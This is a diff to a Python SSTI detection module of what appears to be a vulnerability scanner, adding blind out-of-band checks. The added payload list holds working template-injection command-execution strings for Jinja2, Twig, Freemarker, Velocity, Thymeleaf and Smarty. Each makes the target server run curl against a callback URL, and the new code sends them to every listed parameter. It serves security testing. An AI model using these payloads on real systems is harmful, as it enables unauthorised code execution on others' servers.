@@ -1,6 +1,7 @@
 """服务器端模板注入(SSTI)检测POC"""
 
 import urllib.parse
+from typing import Optional
 
 from modules.poc.base import BasePOC
 from utils.logger import ScanResult
@@ -24,7 +25,26 @@ class SSTIPOC(BasePOC):
         "module", "print", "preview", "format",
     ]
 
-    async def check(self):
+    # OOB 盲检测 payload（不同模板引擎的命令执行语法）
+    OOB_PAYLOADS = [
+        # Jinja2 / Flask
+        ("{{config.__class__.__init__.__globals__['os'].popen('curl {oob_url}').read()}}", "Jinja2 os.popen"),
+        ("{{request.application.__globals__.__builtins__.__import__('os').popen('curl {oob_url}').read()}}", "Jinja2 request"),
+        # Twig / PHP
+        ("{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('curl {oob_url}')}}", "Twig exec"),
+        # Freemarker / Java
+        ("<#assign ex=\"freemarker.template.utility.Execute\"?new()>${{ex(\"curl {oob_url}\")}}", "Freemarker Execute"),
+        # Velocity / Java
+        ("#set($e=\"java.lang.Runtime\".getRuntime().exec(\"curl {oob_url}\"))", "Velocity Runtime"),
+        # Thymeleaf / Spring
+        ("__${new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec(\"curl {oob_url}\").getInputStream()).next()}__", "Thymeleaf RCE"),
+        # Smarty / PHP
+        ("{php}exec('curl {oob_url}');{/php}", "Smarty exec"),
+        # 通用
+        ("{{''.__class__.__mro__[1].__subclasses__()[40]('curl {oob_url}',shell=True,stdout=-1).communicate()}}", "Jinja2 subprocess"),
+    ]
+
+    async def check(self) -> Optional[bool]:
         """
         SSTI检测逻辑：
         1. 对每个参数，先发送正常值获取基线响应
@@ -65,28 +85,71 @@ class SSTIPOC(BasePOC):
 
                 # 严格检测：独特结果必须出现在响应中，且在基线中不存在
                 if self.UNIQUE_RESULT in text and self.UNIQUE_RESULT not in baseline_text:
-                    # 额外验证1：内容类型异常（如从 text/html 变为 text/plain 或其他）
+                    # 额外验证1：内容类型异常
                     ct_changed = ct != baseline_ct and baseline_ct != ""
-                    # 额外验证2：响应长度明显不同（超过基线10%或50字节）
+                    # 额外验证2：响应长度明显不同
                     len_diff = abs(len(text) - len(baseline_text))
                     len_abnormal = len_diff > max(len(baseline_text) * 0.1, 50)
                     # 额外验证3：状态码不同
                     status_diff = status != baseline_status
 
-                    # 至少满足一个额外验证条件，且独特结果长度>=10（极难误碰）
-                    if (ct_changed or len_abnormal or status_diff):
+                    if ct_changed or len_abnormal or status_diff:
                         self.logger.add_result(ScanResult(
                             module="漏洞扫描", name=self.name, severity=self.severity,
                             target=test_url,
                             detail=f"参数 {param} 存在SSTI，服务器对模板语法进行了计算（唯一表达式验证）",
                             evidence=f"Payload: {expr}\n"
-                                     f"响应包含唯一计算结果: {self.UNIQUE_RESULT}\n"
-                                     f"基线长度: {len(baseline_text)}, 响应长度: {len(text)}, 差异: {len_diff}\n"
-                                     f"基线Content-Type: {baseline_ct}, 响应Content-Type: {ct}",
+                                    f"响应包含唯一计算结果: {self.UNIQUE_RESULT}\n"
+                                    f"基线长度: {len(baseline_text)}, 响应长度: {len(text)}, 差异: {len_diff}\n"
+                                    f"基线Content-Type: {baseline_ct}, 响应Content-Type: {ct}",
                             solution="用户输入绝对不能拼接到模板引擎，严格使用白名单渲染；升级模板框架到最新版本",
                             request_raw=resp.get("request_raw", ""),
                             response_raw=resp.get("response_raw", ""),
                         ))
                         return True
 
+        # OOB 盲检测
+        if self.http.oob:
+            return await self._check_oob()
+        return None
+
+    async def _check_oob(self) -> Optional[bool]:
+        """使用 OOB 反连平台检测盲 SSTI"""
+        oob = self.http.oob
+        token = oob.generate_token(prefix="ssti")
+        await oob.register(token, ttl=120)
+        oob_url = oob.get_http_url(token)
+        self.logger.log(f"[SSTI] OOB 盲检测: token={token}")
+
+        for param in self.PARAMS:
+            for template, desc in self.OOB_PAYLOADS:
+                payload = template.format(oob_url=oob_url)
+                encoded = urllib.parse.quote(payload)
+                test_url = f"{self.target.url}?{param}={encoded}"
+                try:
+                    await self.http.get(test_url, timeout=10)
+                except Exception:
+                    pass
+
+        self.logger.log("[SSTI] 等待 OOB 回调 (最多30s)...")
+        entry = await oob.poll(token, timeout=30, interval=2)
+
+        if entry and entry.hit_count > 0:
+            records = entry.records
+            sources = ", ".join(set(r.source_ip for r in records))
+            protocols = ", ".join(set(r.protocol for r in records))
+            self.logger.add_result(ScanResult(
+                module="漏洞扫描",
+                name=f"{self.name}(OOB盲检测)",
+                severity=self.severity,
+                target=self.target.url,
+                detail="目标存在盲 SSTI 漏洞（OOB 反连确认）",
+                evidence=(
+                    f"OOB 收到来自 {sources} 的回调（协议: {protocols}），"
+                    f"命中 {entry.hit_count} 次。Token: {token}\n"
+                    f"说明目标模板引擎执行了用户输入中的系统命令。"
+                ),
+                solution="用户输入绝对不能拼接到模板引擎；使用白名单渲染；升级模板框架",
+            ))
+            return True
         return None
